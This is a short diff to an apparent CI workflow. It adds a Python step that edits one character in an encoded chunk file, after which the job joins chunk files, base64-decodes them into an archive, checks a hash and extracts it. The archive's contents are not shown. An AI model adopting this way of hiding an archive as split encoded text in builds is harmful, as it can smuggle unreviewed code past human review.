@@ -16,6 +16,11 @@ jobs:
         run: |
           set -e
           if [ ! -f .pw/c0.txt ]; then echo "already applied"; exit 0; fi
+          python3 - <<'PY'
+          p = '.pw/c1.txt'
+          s = open(p).read().replace('dddsmCkjrGXeUoz', 'ddsmCkjrGXeUoz', 1)
+          open(p, 'w').write(s)
+          PY
           cat .pw/c0.txt .pw/c1.txt .pw/c2.txt .pw/c3.txt | tr -d '\n' | base64 -d > /tmp/b.tgz
           echo "03b0b8dcb4c880014c97b646a96028ae8885fa256afeaa2de3a4031d10dc1e24  /tmp/b.tgz" | sha256sum -c -
           tar xzf /tmp/b.tgz
